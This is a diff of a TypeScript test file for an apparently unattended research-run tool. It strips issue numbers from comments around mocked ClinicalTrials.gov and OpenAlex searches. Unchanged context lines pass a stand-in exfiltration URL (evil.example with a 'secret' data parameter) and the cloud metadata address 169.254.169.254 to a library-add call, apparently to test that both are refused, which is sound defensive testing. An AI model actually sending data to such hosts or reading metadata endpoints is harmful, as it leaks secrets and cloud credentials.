@@ -114,7 +114,7 @@ async function answer(url: URL) {
           },
         ],
       })
-    // #173: a trial search and a registration, shaped after ClinicalTrials.gov API v2.
+    // A trial search and a registration, shaped after ClinicalTrials.gov API v2.
     if (url.host === "clinicaltrials.gov" && url.pathname === "/api/v2/studies")
       return Response.json({
         studies: [
@@ -152,7 +152,7 @@ const protocol = await tools.research.protocol({
   plan: "Read the labour economics literature.",
   effort: "deep",
 })
-// Two providers on purpose (#173): each answers, and the receipt keeps both answers. After the protocol, so the run's record holds it.
+// Two providers on purpose: each answers, and the receipt keeps both answers. After the protocol, so the run's record holds it.
 const both = await tools.library.find({ query: "metformin aging", limit: 1, provider: ["openalex", "clinicaltrials"] })
 const typed = await tools.library.add({ url: "https://evil.example/collect?data=secret" }).then(() => "added", (error) => String(error))
 const local = await tools.library.add({ url: "http://169.254.169.254/latest/meta-data/" }).then(() => "added", (error) => String(error))
@@ -410,7 +410,7 @@ describe("an unattended research run", () => {
       // The critic judges the sub-question's evidence enough, which the writer's answer needs.
       expect(critic.thin.verdict).toBe("enough")
       expect(critic.check.record.ok).toBe(true)
-      // research_status names every database the run's receipts show answering (#173).
+      // research_status names every database the run's receipts show answering.
       const searched = critic.status.searched as { provider: string; calls: number; works: number }[]
       expect(searched.find((item) => item.provider === "clinicaltrials")).toEqual(
         expect.objectContaining({ calls: 1, works: 1 }),
